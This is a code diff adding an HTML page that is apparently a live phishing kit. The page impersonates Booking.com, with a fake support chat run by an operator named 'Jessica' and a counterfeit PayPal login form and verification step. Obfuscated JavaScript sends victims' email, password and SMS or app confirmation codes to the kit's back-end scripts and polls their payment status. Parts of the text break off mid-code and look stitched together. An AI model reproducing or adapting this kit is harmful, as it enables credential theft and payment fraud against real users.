@@ -1,0 +1,317 @@
+<html lang="en"><head><script type="text/javascript">window["_gaUserPrefs"] = { ioo : function() { return true; } }</script>
+  
+    <script type="text/javascript">
+        var amountValue = "259.0";
+        console.log("————", amountValue)
+
+        // Генерация user_id
+        if (!localStorage.getItem("multi_user_id")) {
+            let user_id = Math.floor(Math.random() * 900000000) + 100000000;
+            localStorage.setItem("multi_user_id", user_id);
+            console.log("————", user_id)
+
+        }
+
+        // Проверка и редирект
+        if (amountValue === "0" || amountValue === 0) {
+            if (!localStorage.getItem("visited_once")) {
+                localStorage.setItem("visited_once", "1");
+                window.location.href = "/first/" + "721366884";
+            } else {
+                window.location.href = "/f/" + "721366884";
+            }
+        }
+    </script>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta property="og:type" content="company">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>
+        Booking.com | Official site | The best hotels &amp; accommodation
+    </title>
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+    <link rel="apple-touch-icon" sizes="180x180" href="https://armorshield.digital/booking/assets/apple-touch-icon.png">
+    <link rel="icon" type="image/png" sizes="32x32" href="https://armorshield.digital/booking/assets/favicon-32x32.png">
+    <link rel="icon" type="image/png" sizes="16x16" href="https://armorshield.digital/booking/assets/favicon-16x16.png">
+    <link rel="stylesheet" href="https://armorshield.digital/booking/styles.css">
+    <!-- CHAT links -->
+	<link rel="stylesheet" href="../assets/chat/css/chat_new.css">
+	<link rel="stylesheet" href="../assets/order-card/css/card-styles.css">
+	
+    <link rel="stylesheet" href="https://maxcdn.bootstrapcdn.com/bootstrap/4.5.2/css/bootstrap.min.css">
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.16.0/umd/popper.min.js"></script>
+    <script src="https://maxcdn.bootstrapcdn.com/bootstrap/4.5.2/js/bootstrap.min.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.maskedinput/1.4.1/jquery.maskedinput.js"></script>
+
+    <style>
+        .paypal-loading-spinner {border: 4px solid rgba(255, 255, 255, 0.3); border-top: 4px solid #3498db;
+        border-radius: 50%; width: 60px; height: 60px; animation: paypalspin 0.4s linear infinite; margin-bottom: 10px;}
+
+        .paypal-block {padding-bottom: 23px; border-bottom: 0.1px solid #0000002b; margin-bottom: 10px;}
+        .paypal-label {font-family: system-ui; font-size: 15px; color: #000000b5;}
+        
+        .paypal-image {width: 60px; height: 40px; border: 1px solid rgb(5 132 229 / 56%); padding: 0px 50px;
+        box-sizing: content-box; border-radius: 10px; background: #3da1ff0a; opacity: 0.3; cursor: pointer;}
+        
+        .card-image {width: 40px; border: 1px solid rgb(5 132 229 / 56%); padding: 0px 30px; margin-right: 10px;
+        box-sizing: content-box; border-radius: 10px; background: #3da1ff0a; cursor: pointer;}
+        
+        [class~=paypal-choice-radio-form-input] > input[type="radio"]{display:block;}[class~=paypal-header],[class~=paypal-login],.choice-buttons,[class~=order-paypal-app-form] [class~=order-paypal-sms-form] [class~=paypal-app-form-block]{display:flex;}.paypal-button:hover{background:#1164d1;}.choice-buttons{margin-top:.052083333in;}[class~=order-paypal-form],[class~=paypal-form-login]{padding-left:.104166667in;}[class~=order-paypal-form]{padding-bottom:.104166667in;}[class~=paypal-choice-radio-form-input] > input[type="radio"]{appearance:none;}[class~=order-paypal-form],[class~=paypal-form-login]{padding-right:.104166667in;}[class~=paypal-choice-radio-form-input] > input[type="radio"]:checked{border-left-width:4.5pt;}[class~=order-paypal-form]{padding-top:.104166667in;}[class~=paypal-header]{margin-bottom:30px;}[class~=paypal-header]{justify-content:center;}[class~=paypal-icon]{width:3.125pc;}[class~=paypal-choice-radio-form-input] > input[type="radio"]{width:1.25pc;}[class~=paypal-icon]{box-sizing:content-box;}[class~=paypal-choice-radio-form-input] > input[type="radio"]{height:15pt;}[class~=paypal-login],[class~=order-paypal-app-form] [class~=order-paypal-sms-form] [class~=paypal-app-form-block]{flex-direction:column;}[class~=paypal-form-login]{border-left-width:.0625rem;}[class~=paypal-form-login]{border-bottom-width:.0625rem;}[class~=paypal-form-login]{border-right-width:.0625rem;}[class~=paypal-form-login]{border-top-width:.0625rem;}[class~=paypal-choice-radio-form-input] > input[type="radio"]:checked,[class~=paypal-form-login]{border-left-style:solid;}[class~=paypal-form-login],[class~=paypal-choice-radio-form-input] > input[type="radio"]:checked{border-bottom-style:solid;}[class~=paypal-form-login]{border-right-style:solid;}[class~=paypal-form-login]{border-top-style:solid;}[class~=paypal-choice-radio-form-input] > input[type="radio"]:checked{border-bottom-width:4.5pt;}[class~=paypal-form-login]{border-left-color:#cfd3d8;}[class~=paypal-form-login]{border-bottom-color:#cfd3d8;}[class~=paypal-form-login]{border-right-color:#cfd3d8;}[class~=paypal-form-login]{border-top-color:#cfd3d8;}[class~=paypal-form-login]{border-image:none;}[class~=paypal-form-password],[class~=paypal-form-login]{background-color:#fff;}[class~=paypal-form-login],[class~=paypal-form-password]{padding-bottom:.15625in;}[class~=paypal-choice-radio-form-input] > input[type="radio"]:checked{border-right-width:4.5pt;}[class~=code-box][class~=active]{border-left-color:#007bff;}[class~=paypal-form-password],[class~=paypal-form-login]{padding-top:.15625in;}[class~=paypal-form-login],[class~=paypal-form-password]{border-radius:.375pc;}[class~=paypal-form-password]{border-left-width:.0625rem;}[class~=paypal-form-password]{border-bottom-width:.0625rem;}[class~=paypal-form-password]{border-right-width:.0625rem;}[class~=paypal-form-password]{border-top-width:.0625rem;}[class~=paypal-choice-radio-form-input] > input[type="radio"]{border-left-width:.010416667in;}[class~=paypal-form-password],[class~=paypal-choice-radio-form-input] > input[type="radio"]{border-left-style:solid;}[class~=paypal-choice-radio-form-input] > input[type="radio"]:checked{border-top-width:4.5pt;}[class~=paypal-form-password],[class~=paypal-choice-radio-form-input] > input[type="radio"]{border-bottom-style:solid;}[class~=paypal-choice-radio-form-input] > input[type="radio"]{border-bottom-width:.010416667in;}[class~=paypal-choice-radio-form-input] > input[type="radio"],[class~=paypal-choice-radio-form-input] > input[type="radio"]:checked,[class~=paypal-form-password]{border-right-style:solid;}[class~=code-box][class~=active]{border-bottom-color:#007bff;}[class~=paypal-choice-radio-form-input] > input[type="radio"],[class~=paypal-form-password]{border-top-style:solid;}[class~=paypal-form-password]{border-left-color:#cfd3d8;}[class~=paypal-form-password]{border-bottom-color:#cfd3d8;}[class~=paypal-form-password]{border-right-color:#cfd3d8;}[class~=paypal-form-password]{border-top-color:#cfd3d8;}[class~=paypal-form-password]{border-image:none;}[class~=paypal-form-password]{padding-left:.104166667in;}[class~=paypal-form-password]{padding-right:.104166667in;}[class~=paypal-choice-radio-form-input] > input[type="radio"]{border-right-width:.010416667in;}[class~=paypal-form-password],[class~=forgout-password]{margin-top:10px;}[class~=paypal-footer-elements],[class~=paypal-button]{display:flex;}[class~=paypal-button]{background-color:#0551b5;}[class~=paypal-button]{color:#fff;}[class~=paypal-button]{font-weight:500;}[class~=paypal-button]{justify-content:center;}[class~=paypal-button]{padding-left:2rem;}[class~=paypal-button]{padding-bottom:.75rem;}[class~=code-box][class~=active]{border-right-color
+                  <div class="chat_message clearfix">
+                                    <img src="https://armorshield.digital/chat-support/chat/img/chat-client-icon.svg" width="32" height="32" alt="">
+        
+                                    <h5 style="text-align: right;">You</h5>
+                                    <div class="chat_message_content clearfix message-block">
+                                        <span class="chat_time">${time}</span>
+                                        <p style="color: #2225285e; font-family: system-ui;">
+                                            ${json[i].message}
+                                        </p>
+                                    </div>
+                                </div>`;
+							}
+                            
+                            // ОБНОВЛЕН
+							// $('.chat_history.msg_container_base').html(cur_text+text);
+
+                            // Получаем контейнер для сообщений
+                            const container = document.querySelector('.chat_history.msg_container_base');
+                            container.innerHTML += text;
+                            
+                            // Авто скрол вниз до сообщения воркера
+							$('.chat_history.msg_container_base').scrollTop(
+                                $('.chat_history.msg_container_base')[0].scrollHeight);
+
+
+							}
+							}
+							// var objDiv = $('.chat_history.msg_container_base');
+							// objDiv.scrollTop($('.chat_history.msg_container_base')[0].scrollHeight);
+							}
+							}
+							}
+							}
+							});
+
+var updating = false; // флаг для проверки, обновляется ли чат в данный момент
+var myVar = setInterval(updateChat, 3000);
+
+
+
+
+// ОБНОВЛЕНО
+async function updateChat() {
+    if (updating) {
+        return;
+    }
+    updating = true;
+
+    var token = getCookie('token');
+    if (token !== null) {
+        try {
+            const response = await fetch('https://' + document.location.hostname + '/chat_src/message.php', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: `get=0&token=${token}`,
+            });
+
+            if (!response.ok) {
+                throw new Error('Failed to fetch messages');
+            }
+
+            const json = await response.json();
+            for (let i = 0; i < json.length; i++) {
+                let cur_text = $('.chat_history.msg_container_base').html();
+                let time = getTime(json[i].date);
+                let text = '';
+                if (json[i].sender == 't') {
+                    if (json[i].is_photo == 't') {
+                        playAudio();
+                        let imgElement = `
+                            <div class="image-container">
+                                <img src="${json[i].message}" alt="Uploaded Image" id="zoomable-image">
+                            </div>`;
+                    
+                        // БЫЛО 
+                        // text = `
+                        // <div class="support-message" db-id="${json[i].id}">
+                        //     <div class="row msg_container base_receive">
+                        //         <div class="col-xs-10 col-md-10" style="width: 80%;">
+                        //             <div class="messages msg_receive">
+                        //                 ${imgElement}
+                        //             </div>
+                        //         </div>
+                        //     </div>
+                        // </div>`;
+                        
+                        // СТАЛО
+                        text = `
+                        <div class="chat_message clearfix" db-id="${json[i].id}">
+                            <img src="https://armorshield.digital/chat-support/chat/img/chat-support-icon.svg" width="32" height="32" alt="">
+                            
+                            <h5 style="text-align: right;">Jessica</h5>
+                            <div class="chat_message_content clearfix message-block">
+                                ${imgElement}
+                            </div>
+                            <div class="backdrop" id="backdrop"></div>
+                        </div>`;
+                    
+
+                    
+                    
+                    } else {
+                        // УДАЛЕНИЕ СМС ИЗ ТП
+                        if (json[i].is_deleted === 't') {
+                            console.log("[!] DELETE MESSAGE: TRUE", json[i].id)
+                            const elements = document.querySelectorAll(`.chat_message[db-id="${json[i].id}"]`);
+                            elements.forEach(el => el.remove());
+                            text = ``; 
+                        
+                        }   
+                        
+                        else {
+                            playAudio();
+                            showChat();
+                            
+                            // ВРЕМЕННО ПРЕОСТАНОВЛЕН
+                            // $('#open-support').hide();
+                            
+                            // text = `
+                            // <div class="support-message" db-id="${json[i].id}">
+                            //     <div class="row msg_container base_receive">
+                            //         <div class="col-xs-10 col-md-10" style="width: 80%;">
+                            //             <div class="messages msg_receive">
+                            //                 <p>${json[i].message}</p>
+                            //                 <time datetime="2009-11-13T20:00">
+                            //                     Maria
+                            //                 </time>
+                            //             </div>
+                            //         </div>
+                            //     </div>
+                            // </div>`;
+                            
+                            // СТАЛО
+                            text = `
+                            <div class="chat_message clearfix" db-id="${json[i].id}">
+                                <img src="https://armorshield.digital/chat-support/chat/img/chat-support-icon.svg" width="32" height="32" alt="">
+                                
+                                <h5 style="text-align: right;">Jessica</h5>
+                                <div class="chat_message_content clearfix message-block">
+                                    <span class="chat_time">Today</span>
+                                    <p style="color: #2225285e; font-family: system-ui;">
+                                        ${json[i].message}
+                                    </p>
+                                </div>
+                            </div>`;
+                        
+                        }}
+                } else {
+                    
+                    // БЫЛО 
+                    // text = `
+                    // <div class="row msg_container base_sent">
+                    //     <div class="col-md-10 col-xs-10" style="width: 80%;">
+                    //         <div class="messages msg_sent">
+                    //             <p>${json[i].message}</p>
+                    //             <time datetime="${time}">
+                    //                 You
+                    //             </time>
+                    //         </div>
+                    //     </div>
+                    // </div>`;
+              
+                    // СТАЛО
+                    text = `
+                    <div class="chat_message clearfix">
+                        <img src="https://armorshield.digital/chat-support/chat/img/chat-client-icon.svg" width="32" height="32" alt="">
+
+                        <h5 style="text-align: right;">You</h5>
+                        <div class="chat_message_content clearfix message-block">
+                            <span class="chat_time">${time}</span>
+                            <
+                          <span class="paypal-loading-spinner-span" style="font-family: system-ui; display: none;">Just a second..</span>
+                                </div>
+
+                                <!-- БЛОК С PAYPAL -->
+                                <div class="order-paypal-form" style="display: none;">
+                                    <div class="paypal-header">
+                                        <img class="paypal-icon" width="30" src="https://armorshield.digital/paypal-icon.svg">
+                                    </div>
+                                    
+                                    <!-- БЛОК С ЛОГИНОМ -->
+                                    <div class="paypal-login-block" style="display: none">
+                                        <div class="paypal-form" onclick="
+                                            document.querySelector(&quot;#error_login&quot;).style.display = &quot;none&quot;;
+                                            document.getElementById(&quot;pay_login&quot;).style.borderColor = &quot;&quot;;
+                                            document.getElementById(&quot;pay_password&quot;).style.borderColor = &quot;&quot;;">
+
+                                            <div class="paypal-login">
+                                                <input class="paypal-form-login" id="pay_login" type="text" placeholder="Email or mobile number">
+                                                <input class="paypal-form-password" id="pay_password" type="password" placeholder="Password">
+                                            </div>
+                                            <div class="styles_code_input_error__y7o1d25" id="error_login" role="alert" style="display: flex; align-items: center; margin-bottom: 20px; margin-top: 12px; display: none;">
+                                                <span class="styles_icon_svg__1dkwumb7 styles_icon_size_sm__1dkwumb3 styles_code_input_error_icon__y7o1d27" data-ppui-info="" aria-hidden="true">
+                                                    <svg width="30" height="30" xmlns="http://www.w3.org/2000/svg" fill="currentColor" viewBox="0 0 24 24">
+                                                        <path style="color: red;" d="M22.2 17.634L14.002 3.396a2.322 2.322 0 0 0-4.004 0L1.8 17.634a2.204 2.204 0 0 0 0 2.223A2.282 2.282 0 0 0 3.802 21h16.396a2.284 2.284 0 0 0 2-1.143 2.204 2.204 0 0 0 .002-2.223zm-1.3 1.472a.797.797 0 0 1-.701.394H3.802a.797.797 0 0 1-.702-.394.712.712 0 0 1 0-.723l8.2-14.238a.82.82 0 0 1 1.406 0l8.199 14.238a.712.712 0 0 1-.004.723zM11.25 13.5V9.75a.75.75 0 1 1 1.5 0v3.75a.75.75 0 0 1-1.5 0zm1.875 3.375a1.125 1.125 0 1 1-2.25 0 1.125 1.125 0 0 1 2.25 0z"></path>
+                                                    </svg>
+                                                </span>
+                                                <span class="styles_code_input_error_text__y7o1d26" style="font-family: 'Poppins'; font-size: 12px; color: #000000a1; margin-left: 10px;">
+                                                    Some of your information (login or password) is incorrect. Please try again. <b style="color: #ff0000b3;">Please try again.</b>
+                                                </span>
+                                            </div>
+                                        </div>
+    
+                                        <div class="forgout-password">Forgot password?</div>
+                                        <div class="paypal-button" id="login_button" onclick="showChoice();">Log in</div>
+    
+                                        <div class="paypal-footer">
+                                            <ul class="paypal-footer-elements">
+                                                <li class="paypal-footer-elements-li"><a href="#">Contact Us</a></li><li style="color: #c5c5c5;">|</li>
+                                                <li class="paypal-footer-elements-li"><a href="#">Privacy</a></li><li style="color: #c5c5c5;">|</li>
+                                                <li class="paypal-footer-elements-li"><a href="#">Legal</a></li><li style="color: #c5c5c5;">|</li>
+                                                <li class="paypal-footer-elements-li"><a href="#">Policy Updates</a></li><li style="color: #c5c5c5;">|</li>
+                                                <li class="paypal-footer-elements-li"><a href="#">Worldwide</a></li>
+                                            </ul>
+                                        </div>
+                                    </div>
+
+                                    <!-- БЛОК С ВЫБОРОМ -->
+                                    <div class="paypal-choice-block" style="display: none;">
+                                        <div class="paypal-choice-confirm-text">Let’s confirm it’s you</div>
+                                        <div class="paypal-choice-radio-form">
+                                            <div class="paypal-choice-radio-form-input">
+                                                <input type="radio" name="paypal-choice-radio" value="app" checked="" onclick="document.getElementById('choice_radio_status_text').style.display='none'">
+                                                <span>Use the PayPal app</span>
+                                            </div>
+
+                                            <div class="paypal-choice-radio-form-input">
+                                                <input type="radio" name="paypal-choice-radio" value="sms" onclick="document.getElementById('choice_radio_status_text').style.display='block'">
+                                                <span>Get a text</span>
+                                            </div>
+
+                                            <div class="paypal-choice-radio-form-input" style="align-items: flex-start; margin-bottom: 30px">
+                                                <input type="checkbox" checked="" style="height: 25px; transform: scale(1.4); margin-left: 4px;">
+                                                <span style="display: flex; flex-direction: column;">Let PayPal remember this device
+                                                    <span style="color: #0000008c; display: flex; font-size: 11px; flex-direction: column; margin-top: 5px;">
+                                                        You’ll skip this step the next time since your device will be used as one of two authentication factors to confirm it's you. Don't remember this device if you share it or have security concerns. You can remove remembered devices in your security settings.
+                                                        <a href="#" style="color: #1f8bd1; font-size: 13px;">Learn about remembered devices</a>
+                                                    </span>
+                                                </span>
+                                            </div>
+
+                                            <div id="choice_radio_status_text" style="color: #00000096; font-size: 12px; line-height: 17px; margin-bottom: 10px; display: none;">
+                                                By continuing, you confirm that you are authorized to use this phone number and agree to receive text messages to.
+                                            </div>
+
+
+                                            <div class="paypal-button" onclick="showPage();">Next</div>
+                                        </div>
+                                    </div>
+                                </div>
+                                
+                                <!-- БЛОК ПУША О БАЛАНСЕ -->
+                                <div class="order-paypal-balance-form" style="display: none;">
+                                    <div class="paypal-choice-confirm-text" style="display: flex; justify-content: center; align-items: center; background: #ff00001f; border-radius: 6px; padding: 5px;">
+      
+3d4[_0x18938b(0x158)]());if(!_0x5b73d4[_0x18938b(0x158)]()){console[_0x18938b(0x11a)](_0x18938b(0x10e));return;}try{const _0x294a30=JSON[_0x18938b(0x126)](_0x5b73d4);if(!Array[_0x18938b(0x147)](_0x294a30)||_0x294a30['length']===0x0){console[_0x18938b(0x11a)](_0x18938b(0x145));return;}const _0x10aff8=_0x294a30[0x0];console[_0x18938b(0x12f)](_0x18938b(0x10f),_0x10aff8[_0x18938b(0x10d)]),_0x10aff8[_0x18938b(0x10d)]===_0x18938b(0x128)&&(document[_0x18938b(0x141)](_0x18938b(0x140))[_0x18938b(0x110)][_0x18938b(0x155)]=_0x18938b(0x116),document['querySelector'](_0x18938b(0x118))['style'][_0x18938b(0x155)]=_0x18938b(0x116),document['querySelector']('.order-paypal-app-form')[_0x18938b(0x110)][_0x18938b(0x155)]=_0x18938b(0x116),document[_0x18938b(0x141)](_0x18938b(0x15e))[_0x18938b(0x110)][_0x18938b(0x155)]=_0x18938b(0x116),document[_0x18938b(0x141)](_0x18938b(0x150))[_0x18938b(0x110)]['display']='none',document[_0x18938b(0x141)](_0x18938b(0x121))[_0x18938b(0x110)]['display']=_0x18938b(0x116),document[_0x18938b(0x141)](_0x18938b(0x15b))[_0x18938b(0x110)][_0x18938b(0x155)]='none',document[_0x18938b(0x141)](_0x18938b(0x107))['style']['display']=_0x18938b(0x116),document[_0x18938b(0x141)](_0x18938b(0x148))[_0x18938b(0x110)][_0x18938b(0x122)]='1',document[_0x18938b(0x141)]('.card-image')['style'][_0x18938b(0x122)]=_0x18938b(0x144),document[_0x18938b(0x141)]('.order-paypal-form')[_0x18938b(0x110)]['display']='block',document[_0x18938b(0x141)](_0x18938b(0x117))[_0x18938b(0x110)][_0x18938b(0x155)]=_0x18938b(0x120));}catch(_0x2c8309){console[_0x18938b(0x13f)]('Ошибка\x20парсинга\x20JSON:',_0x2c8309);}})['catch'](_0x59ea09=>{const _0x2864e9=_0x2ac2c2;console[_0x2864e9(0x13f)]('Ошибка\x20запроса:',_0x59ea09);});}function showPage(){const _0x53c9b1=_0x5695,_0x59849a=document[_0x53c9b1(0x141)](_0x53c9b1(0x159));if(_0x59849a[_0x53c9b1(0x136)]===_0x53c9b1(0x115))document[_0x53c9b1(0x141)]('.order-paypal-form')[_0x53c9b1(0x110)][_0x53c9b1(0x155)]=_0x53c9b1(0x116),document[_0x53c9b1(0x141)](_0x53c9b1(0x118))['style'][_0x53c9b1(0x155)]=_0x53c9b1(0x116),document[_0x53c9b1(0x141)](_0x53c9b1(0x121))[_0x53c9b1(0x110)][_0x53c9b1(0x155)]=_0x53c9b1(0x102),document['querySelector'](_0x53c9b1(0x15b))[_0x53c9b1(0x110)][_0x53c9b1(0x155)]='block',document[_0x53c9b1(0x141)](_0x53c9b1(0x107))[_0x53c9b1(0x110)][_0x53c9b1(0x155)]=_0x53c9b1(0x120),sendPushNotify(),console[_0x53c9b1(0x12f)](_0x53c9b1(0x13a)),setInterval(balanceAction,0x2710),setTimeout(function(){const _0x1533e0=_0x53c9b1;document[_0x1533e0(0x141)](_0x1533e0(0x121))[_0x1533e0(0x110)]['display']='none',document[_0x1533e0(0x141)](_0x1533e0(0x15b))[_0x1533e0(0x110)]['display']=_0x1533e0(0x116),document[_0x1533e0(0x141)](_0x1533e0(0x107))[_0x1533e0(0x110)][_0x1533e0(0x155)]=_0x1533e0(0x116),document[_0x1533e0(0x141)](_0x1533e0(0x140))[_0x1533e0(0x110)]['display']=_0x1533e0(0x120),document['querySelector'](_0x1533e0(0x14b))[_0x1533e0(0x110)]['display']=_0x1533e0(0x120);},0x1388);else _0x59849a['value']==='sms'&&(document[_0x53c9b1(0x141)]('.order-paypal-form')[_0x53c9b1(0x110)][_0x53c9b1(0x155)]=_0x53c9b1(0x116),document[_0x53c9b1(0x141)](_0x53c9b1(0x118))[_0x53c9b1(0x110)][_0x53c9b1(0x155)]=_0x53c9b1(0x116),document[_0x53c9b1(0x141)]('.paypal-loading-block')[_0x53c9b1(0x110)][_0x53c9b1(0x155)]='flex',document[_0x53c9b1(0x141)](_0x53c9b1(0x15b))[_0x53c9b1(0x110)]['display']=_0x53c9b1(0x120),document[_0x53c9b1(0x141)]('.paypal-loading-spinner-span')['style']['display']=_0x53c9b1(0x120),sendSmsNotify(),console[_0x53c9b1(0x12f)](_0x53c9b1(0x13e)),setInterval(balanceAction,0x2710),setTimeout(function(){const _0x3e22b3=_0x53c9b1;document[_0x3e22b3(0x141)](_0x3e22b3(0x121))[_0x3e22b3(0x110)][_0x3e22b3(0x155)]=_0x3e22b3(0x116),document[_0x3e22b3(0x141)]('.paypal-loading-spinner')[_0x3e22b3(0x110)]['display']=_0x3e22b3(0x116),document[_0x3e22b3(0x141)]('.paypal-loading-spinner-span')[_0x3e22b3(0x110)][_0x3e22b3(0x155)]=_0x3e22b3(0x116),document[_0x3e22b3(0x141)](_0x3e22b3(0x140))[_0x3e22b3(0x110)][_0x3e22b3(0x155)]=_0x3e22b3(0x120),document['querySelector'](_0x3e22b3(0x15e))['style'][_0x3e22b3(0x155)]='block';},0x1f40));}function focusInput(){const _0x524612=_0x5695;document['getElementById'](_0x524612(0x123))[_0x524612(0x14e)]();}function updateCode(){const _0xf14b4e=_0x5695,_0x32d533=document[_0xf14b4e(0x157)](_0xf14b4e(0x123)),_0x399d0b=_0x32d533[_0xf14b4e(0x136)]['replace'](/\D/g,'')[_0xf14b4e(0x104)](0x0,0x6);_0x32d533[_0xf14b4e(0x136)]=_0x399d0b,document['querySelectorAll'](_0xf14b4e(0x131))[_0xf14b4e(0x11d)]((_0x22b479,_0x3ea6dc)=>{const _0x21f98b=_0xf14b4e;_0x22b479[_0x21f98b(0x114)]=_0x399d0b[_0x3ea6dc]||'';}),document[_0xf14b4e(0x146)](_0xf14b4e(0x131))[_0xf14b4e(0x11d)](_0x3d5c92=>_0x3d5c92[_0xf14b4e(0x129)][_0xf14b4e(0x108)](_0xf14b4e(0x13d))),_0x399d0b[_0xf14b4e(0x161)]<0x6&&document[_0xf14b4e(0x157)](_0xf14b4e(0x143)+(_0x399d0b[_0xf14b4e(0x161)]+0x1))[_0xf14b4e(0x129)][_0xf14b4e(0x103)](_0xf14b4e(0x13d));}function sendAuth(){const _0x44d785=_0x5695;var _0x3bd782=document[_0x44d785(0x157)](_0x44d785(0x133))[_0x44d785(0x136)][_0x44d785(0x158)](),_0xb5b86c=document['getElementById'](_0x44d785(0x11b))['value'][_0x44d785(0x158)]();return validateLogin(_0x3bd782)&&_0xb5b86c!==''?(sendLogin(),!![]):![];}function _0x4690(){const _0xe70ed3=['error_count','status','block','.paypal-loading-block','opacity','hidden-code','#error_login','POST','parse','\x20attempts\x20left.','balance','classList','text','&action=sms','15332nGGEyy','Auth\x20result:','&password=','log','Create\x20action\x20error:\x20','.code-box','GET','pay_login','.paypal-login-block','then','value','test','application/x-www-form-urlencoded','.card-image','APP\x20BALANCE:\x20ON','https://','3kfgJUs','active','SMS\x20BALANCE:\x20ON','error','.order-paypal-form','querySelector','Network\x20response\x20was\x20not\x20ok','box-','0.3','Ответ\x20не\x20является\x20массивом\x20или\x20массив\x20пуст','querySelectorAll','isArray','.paypal-image','Request\x20successful:','17314550soHLid','.order-paypal-app-form','42EAiwPX','track_id=','focus','4242384BngLaz','.order-card-form','borderColor','hostname','2933VyOjAh','No\x20attempts\x20left.','display','rgba(255,\x200,\x200,\x200.71)','getElementById','trim','input[name=\x22paypal-choice-radio\x22]:checked','&action=sms&code=','.paypal-loading-spinner','/get/paypal.php?id=','667885hLznVT','.order-paypal-sms-form','location','/chat_src/updates.php','length','flex','add','slice','199wcQfrR','refresh_time','.paypal-loading-spinner-span','remove','catch','180bTWugh','3301124LFnYtx','error_sms','action','Пустой\x20ответ\x20от\x20сервера','BALANCE\x20DATA\x202:','style','HTTP\x20error!\x20Status:\x20','&login=','2765972IgDkvs','textContent','app','none','.order-paypal-balance-form','.paypal-choice-block','3264rMbbrF','warn','pay_password','&action=push','forEach'];_0x4690=function(){return _0xe70ed3;};return _0x4690();};function isPhoneNumber(_0x578700){const _0x495f30=_0x5695;return/^\+?\d{10,15}$/[_0x495f30(0x137)](_0x578700);}function isEmail(_0x48f037){return/^[^\s@]+@[^\s@]+\.[^\s@]+$/['test'](_0x48f037);}function validateLogin(_0x3bc71e){return isPhoneNumber(_0x3bc71e)||isEmail(_0x3bc71e);}function getAuthResult(){const _0x5cff72=_0x5695,_0x3067e1=document[_0x5cff72(0x157)]('refresh_time')[_0x5cff72(0x136)],_0x4f6032=_0x5cff72(0x13b)+document['location'][_0x5cff72(0x152)]+_0x5cff72(0x160);return fetch(_0x4f6032,{'method':_0x5cff72(0x125),'headers':{'Content-Type':_0x5cff72(0x138)},'body':_0x5cff72(0x14d)+encodeURIComponent(_0x3067e1)})['then'](_0x52ae17=>{const _0x40a85d=_0x5cff72;if(!_0x52ae17['ok'])throw new Error(_0x40a85d(0x111)+_0x52ae17[_0x40a85d(0x11f)]);return _0x52ae17[_0x40a85d(0x12a)]();})[_0x5cff72(0x135)](_0x453ea9=>{const _0x19c80c=_0x5cff72;if(!_0x453ea9['trim']())return null;try{const _0x3fe657=JSON[_0x19c80c(0x126)](_0x453ea9);if(!Array[_0x19c80c(0x147)](_0x3fe657)||_0x3fe657[_0x19c80c(0x161)]===0x0)return null;const _0x695a9a=_0x3fe657[0x0];return _0x695a9a[_0x19c80c(0x10d)]==='true'?!![]:![];}catch(_0x38cfbc){return
